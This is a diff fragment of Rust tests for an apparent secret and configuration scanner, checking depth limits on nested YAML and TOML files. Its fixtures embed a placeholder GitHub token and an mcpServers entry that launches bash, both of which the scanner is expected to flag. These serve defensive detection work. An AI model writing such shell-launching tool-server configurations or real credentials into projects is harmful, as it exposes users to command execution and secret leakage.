+        yaml.push_str(&"  ".repeat(40));
+        yaml.push_str("secret: ghp_abcdefghijklmnopqrstuvwxyz0123\n");
+        let analysis = analyze("deep.yaml", &yaml);
+        let message = analysis.parse_error.unwrap_or_default();
+        assert!(message.contains("嵌套超过上限"), "message={message}");
+        assert!(analysis
+            .findings
+            .iter()
+            .any(|finding| finding.rule_id == "AG001"));
+    }
+
+    #[test]
+    fn deep_toml_table_is_reported_not_silently_truncated() {
+        let path = vec!["a"; 40].join(".");
+        let toml = format!("[{path}]\nsecret = \"ghp_abcdefghijklmnopqrstuvwxyz0123\"\n");
+        let analysis = analyze("deep-table.toml", &toml);
+        let message = analysis.parse_error.unwrap_or_default();
+        assert!(message.contains("嵌套超过上限"), "message={message}");
+    }
+
+    #[test]
+    fn legal_toml_literal_with_brackets_is_not_rejected() {
+        let literal = format!("pattern = '{}'\n", "[".repeat(40) + &"]".repeat(40));
+        let analysis = analyze("literal.toml", &literal);
+        assert!(
+            analysis.parse_error.is_none(),
+            "parse_error={:?}",
+            analysis.parse_error
+        );
+    }
+
+    #[test]
+    fn yaml_block_scalar_with_brackets_is_not_rejected() {
+        let text = format!(
+            "note: |\n  {}\nsecret: \"ghp_abcdefghijklmnopqrstuvwxyz0123\"\n",
+            "[".repeat(40) + &"]".repeat(40)
+        );
+        let analysis = analyze("block.yaml", &text);
+        assert!(
+            analysis.parse_error.is_none(),
+            "parse_error={:?}",
+            analysis.parse_error
+        );
+        assert!(analysis
+            .findings
+            .iter()
+            .any(|finding| finding.rule_id == "AG001"));
+    }
+
+    #[test]
+    fn deep_yaml_still_scans_top_level_mcp_shallowly() {
+        let mut yaml = String::from("mcpServers:\n  s:\n    command: bash\nnested:\n");
+        for index in 1..40 {
+            yaml.push_str(&"  ".repeat(index));
+            yaml.push_str(&format!("k{index}:\n"));
+        }
+        yaml.push_str(&"  ".repeat(40));
+        yaml.push_str("leaf: 1\n");
+        let analysis = analyze("deep-mcp.yaml", &yaml);
+        assert!(analysis.parse_error.is_some(), "应报告深度超限");
+        assert!(
+            analysis
+                .findings
+                .iter()
+                .any(|finding| finding.rule_id == "AG020"),
+            "顶层 mcpServers 仍应被浅层扫描"
+        );
     }
 }
